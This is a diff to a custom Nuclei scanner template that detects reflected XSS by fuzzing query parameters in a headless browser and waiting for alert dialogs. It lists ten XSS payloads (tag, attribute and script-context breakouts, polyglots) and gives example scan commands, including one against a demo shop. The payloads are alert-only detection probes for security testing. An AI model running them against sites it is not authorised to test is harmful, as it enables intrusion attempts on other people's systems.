@@ -1,3 +1,69 @@
+# ==============================================================================
+# USAGE
+# ==============================================================================
+#
+# Standard scan (uses the 10 built-in XSS payloads below):
+#
+#   nuclei -t <path-to-template>/headless-xss.yaml -headless -dast -u "<target-url>"
+#
+# Example:
+#
+#   nuclei -t ~/k11h/nuclei-templates-custom/headless/headless-xss.yaml \
+#     -headless -dast -u "https://ginandjuice.shop/catalog?searchTerm=123"
+#
+# ------------------------------------------------------------------------------
+#
+# Custom payload (REPLACES the 10 built-in payloads, not additive):
+# pass your own payload via -var custom_payload="<your-payload>"
+#
+#   nuclei -t <path-to-template>/headless-xss.yaml -headless -dast \
+#     -u "<target-url>" -var custom_payload="<your-payload>"
+#
+# Examples:
+#
+#   nuclei -t ~/k11h/nuclei-templates-custom/headless/headless-xss.yaml \
+#     -headless -dast -u "https://ginandjuice.shop/catalog?searchTerm=123" \
+#     -var custom_payload="<svg onload=alert(1)>"
+#
+#   nuclei -t ~/k11h/nuclei-templates-custom/headless/headless-xss.yaml \
+#     -headless -dast -u "https://example.com/search?q=1" \
+#     -var custom_payload="\"><script>alert(document.domain)</script>"
+#
+# ------------------------------------------------------------------------------
+#
+# False-positive guard:
+# - Every default payload embeds a per-scan random number ({{num}}) inside the
+#   alert() call, and the matcher requires the dialog message to equal that
+#   exact number (xss_detected_message == num). This prevents matching on
+#   unrelated dialogs already present on the page (cookie banners, existing
+#   alert() calls, etc.) -- same mechanism as headless-dom-xss.yaml.
+# - The custom_scan block (when -var custom_payload is set) only checks
+#   xss_detected == true, without the num check. This is intentional and
+#   cannot be worked around: values passed via -var are inserted literally
+#   and are NOT re-templated, so a payload like
+#   -var 'custom_payload=<svg onload=alert({{num}})>' would send the literal
+#   string "{{num}}" to the target instead of the actual random number
+#   (verified). If false-positive protection matters for a specific manual
+#   run, use a payload with your own unique/unguessable marker string
+#   instead, e.g. -var 'custom_payload=<svg onload=alert("k11h_check_1")>'.
+#
+# Notes:
+# - Leave custom_payload unset (default) to run all 10 built-in payloads
+#   (default_scan block below, up to 10 requests, stops at first match).
+# - When custom_payload is set, ONLY that single payload is sent (1 request,
+#   custom_scan block below) -- the 10 defaults are not sent at all.
+# - Implemented via Nuclei's `flow` conditional execution: exactly one of the
+#   two headless blocks runs per scan, never both. (An earlier version of
+#   this template used a per-payload DSL ternary trick, which looked correct
+#   in isolated tests but still fired all 10 requests when the custom payload
+#   didn't trigger a dialog match -- the ternary only blanks the payload
+#   VALUE, it doesn't skip the REQUEST. flow-based block selection avoids
+#   that trap entirely.)
+# - Only single string payloads are supported via -var (no file paths --
+#   Nuclei does not variable-substitute file-based payload references).
+#
+# ==============================================================================
+
 id: k11h-xss-headless
 info:
   name: K11H XSS Detection - Headless Dialog
@@ -10,9 +76,25 @@ info:
 
 variables:
   xss_dialog_timeout: "2s"  # Default value, can be adjusted
+  num: "{{rand_int(10000, 99999)}}"  # Per-scan random marker, embedded in default
+                                      # payloads and checked in the matcher to
+                                      # rule out false positives from unrelated
+                                      # dialogs already present on the page.
+  custom_payload: ""        # Optional: supply your own payload to REPLACE the
+                             # 10 built-in defaults (not additive).
+                             # Empty (default) = use the 10 built-in payloads.
+                             # Override: -var custom_payload="<your-payload>"
+
+flow: |
+  if (template["custom_payload"] == "") {
+    headless("default_scan")
+  } else {
+    headless("custom_scan")
+  }
 
 headless:
-  - steps:
+  - id: default_scan
+    steps:
       - action: navigate
         args:
           url: "{{BaseURL}}"
@@ -26,16 +108,52 @@ headless:
 
     payloads:
       xss:
-        - "\"><img src onerror=alert(1)>"               # Attribute breakout + event handler
-        - "\"autofocus onfocus=alert(2)//"              # Attribute injection + comment bypass
-        - "</script><script>alert(3)</script>"          # Script context breakout
-        - "'-alert(4)-'"                                # Expression context (template literals)
-        - "\\'-alert(5)//"                              # Escaped quote bypass
-        - "javascript:alert(6)"                         # Protocol handler (href, src)
-        - "\"'--!><svg onload=alert(7)>"                # Polyglot: quote+comment+tag
-        - "'><img src=x onerror=alert(8)>"              # Single quote breakout
-        - "<svg/onload=alert(9)>"                       # Compact SVG
-        - "<img src=x onerror=alert(10)>"               # Simple img (HTML context)
+        - "\"><img src onerror=alert({{num}})>"               # Attribute breakout + event handler
+        - "\"autofocus onfocus=alert({{num}})//"              # Attribute injection + comment bypass
+        - "</script><script>alert({{num}})</script>"          # Script context breakout
+        - "'-alert({{num}})-'"                                # Expression context (template literals)
+        - "\\'-alert({{num}})//"                              # Escaped quote bypass
+        - "javascript:alert({{num}})"                         # Protocol handler (href, src)
+        - "\"'--!><svg onload=alert({{num}})>"                # Polyglot: quote+comment+tag
+        - "'><img src=x onerror=alert({{num}})>"              # Single quote breakout
+        - "<svg/onload=alert({{num}})>"                       # Compact SVG
+        - "<img src=x onerror=alert({{num}})>"                # Simple img (HTML context)
+
+    fuzzing:
+      - part: query
+        mode: multiple
+        fuzz:
+          - "{{xss}}"
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "xss_detected == true"
+          - "xss_detected_message == num"
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - 'host'
+        name: request_url
+
+  - id: custom_scan
+    steps:
+      - action: navigate
+        args:
+          url: "{{BaseURL}}"
+
+      - action: waitdialog
+        name: xss_detected
+        args:
+          max-duration: "{{xss_dialog_timeout}}"
+
+    stop-at-first-match: true
+
+    payloads:
+      xss:
+        - "{{custom_payload}}"
 
     fuzzing:
       - part: query
